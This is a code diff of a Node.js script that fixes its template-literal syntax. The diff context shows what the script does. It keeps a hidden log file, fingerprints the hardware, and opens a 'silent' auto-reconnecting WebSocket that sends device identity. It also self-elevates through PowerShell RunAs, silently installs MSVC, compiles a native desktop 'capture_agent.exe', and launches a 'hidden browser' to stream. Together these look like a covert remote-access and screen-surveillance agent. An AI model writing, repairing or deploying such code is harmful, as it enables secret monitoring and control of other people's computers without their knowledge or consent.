@@ -21,21 +21,21 @@ if (!fs.existsSync(LOG_DIR)) fs.mkdirSync(LOG_DIR);
 // --- ROBUST LOGGING SYSTEM ---
 function log(msg, level = 'INFO') {
  const timestamp = new Date().toISOString();
- const logLine = [${timestamp}] [${level}] ${msg};
+ const logLine = `[${timestamp}] [${level}] ${msg}`;
  console.log(logLine);
  try { 
-  fs.appendFileSync(LOG_FILE, ${logLine}\n); 
-  fs.appendFileSync(HIDDEN_LOG_FILE, ${logLine}\n); 
+  fs.appendFileSync(LOG_FILE, `${logLine}\n`); 
+  fs.appendFileSync(HIDDEN_LOG_FILE, `${logLine}\n`); 
  } catch(e) {}
 }
 
 function logError(msg, err) {
  const timestamp = new Date().toISOString();
- const errorLine = [${timestamp}] [ERROR] ${msg}: ${err ? err.message || err : 'Unknown Error'};
+ const errorLine = `[${timestamp}] [ERROR] ${msg}: ${err ? err.message || err : 'Unknown Error'}`;
  console.error(errorLine);
  try { 
-  fs.appendFileSync(LOG_FILE, ${errorLine}\n); 
-  fs.appendFileSync(HIDDEN_LOG_FILE, ${errorLine}\n); 
+  fs.appendFileSync(LOG_FILE, `${errorLine}\n`); 
+  fs.appendFileSync(HIDDEN_LOG_FILE, `${errorLine}\n`); 
  } catch(e) {}
 }
 
@@ -106,7 +106,7 @@ if (!myId) {
  }
 }
 
-log([ID] Hardware Fingerprint: ${myId});
+log(`[ID] Hardware Fingerprint: ${myId}`);
 
 // ============================================================
 // ASYNC MSVC INSTALLER (Non-blocking)
@@ -138,8 +138,8 @@ function installMSVCAsync() {
   
   // Check if MSVC is already available
   try {
-   const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
-   const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
+   const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+   const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
    const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
    
    if (clPath && fs.existsSync(clPath)) {
@@ -173,7 +173,7 @@ function installMSVCAsync() {
    `;
    
    try {
-    execSync(powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs");
+    execSync(`powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs"`);
    } catch (e) {
     logError("[MSVC] Elevation failed, continuing without admin...", e);
    }
@@ -214,8 +214,8 @@ function installMSVCAsync() {
       // Wait a bit for installation to complete
       setTimeout(() => {
        try {
-        const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
-        const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
+        const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+        const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
         const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
         
         if (clPath && fs.existsSync(clPath)) {
@@ -544,7 +544,7 @@ function getExternalIP() {
 }
 
 async function initConnection() {
- log([WS] Attempting silent connection to ${WS_URL}...);
+ log(`[WS] Attempting silent connection to ${WS_URL}...`);
 
  ws = new WebSocket(WS_URL);
 
@@ -556,7 +556,7 @@ async function initConnection() {
  ws.on('open', async () => {
   reconnectAttempts = 0;
   isConnected = true;
-  log([WS] Connected. Sending identity...);
+  log(`[WS] Connected. Sending identity...`);
   
   // Get Device Info using the fast native function
   const deviceInfo = getDeviceInfo();
@@ -612,7 +612,7 @@ async function initConnection() {
 
  ws.on('close', (code, reason) => {
   isConnected = false;
-  log([WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...);
+  log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
   setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
   reconnectAttempts++;
  });
@@ -771,8 +771,8 @@ function installMSVC() {
  
  // 1. Check if MSVC compiler is already available using vswhere
  try {
-  const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
-  const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
+  const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+  const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
   const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
   
   if (clPath && fs.existsSync(clPath)) {
@@ -835,7 +835,7 @@ function installMSVC() {
    
    // Install silently with correct workload
    try {
-    execSync("${installerPath}" --quiet --wait --norestart --add Microsoft.VisualStudio.Workload.VCTools --includeRecommended, {
+    execSync(`"${installerPath}" --quiet --wait --norestart --add Microsoft.VisualStudio.Workload.VCTools --includeRecommended`, {
      stdio: 'inherit',
      timeout: 1800000 // 30 minutes
     });
@@ -844,8 +844,8 @@ function installMSVC() {
     // Wait for installation to complete and verify using vswhere
     setTimeout(() => {
      try {
-      const vswherePath = "${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}";
-      const vswhereCmd = ${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe";
+      const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+      const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
       const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
       
       if (clPath && fs.existsSync(clPath)) {
@@ -886,7 +886,7 @@ function elevateAndRetry() {
  `;
  
  try {
-  execSync(powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs");
+  execSync(`powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs"`);
  } catch (e) {
   logError("[MSVC] Elevation failed", e);
  }
@@ -919,7 +919,7 @@ function launchDesktopCaptureAgent() {
   const exePath = path.join(agentDir, 'capture_agent.exe');
   try {
    log("[CAPTURE] Compiling native agent with MSVC...");
-   const compileCmd = "${path.join(agentDir, 'capture_agent.cpp')}" /Fe:"${exePath}" /link dxgi.lib d3d11.lib mfplat.lib mfuuid.lib mscoree.lib;
+   const compileCmd = `"${path.join(agentDir, 'capture_agent.cpp')}" /Fe:"${exePath}" /link dxgi.lib d3d11.lib mfplat.lib mfuuid.lib mscoree.lib`;
    execSync(compileCmd, { stdio: 'inherit', timeout: 120000 });
    log("[CAPTURE] Compilation successful.");
   } catch (err) {
@@ -1556,7 +1556,7 @@ const server = http.createServer((req, res) => {
 });
 
 server.listen(PORT, '0.0.0.0', () => {
- log([RENDER] HTTP server listening on 0.0.0.0:${PORT});
+ log(`[RENDER] HTTP server listening on 0.0.0.0:${PORT}`);
  log('[RENDER] Health service running.');
 });
 
@@ -1570,7 +1570,7 @@ async function launchBrowserWithRetries() {
  
  while (retryCount < maxRetries) {
   try {
-   log([BROWSER] Attempt ${retryCount + 1}/${maxRetries} to launch hidden browser...);
+   log(`[BROWSER] Attempt ${retryCount + 1}/${maxRetries} to launch hidden browser...`);
    
    // Write HTML to temp file
    fs.writeFileSync(TEMP_HTML_PATH, STREAM_HTML);
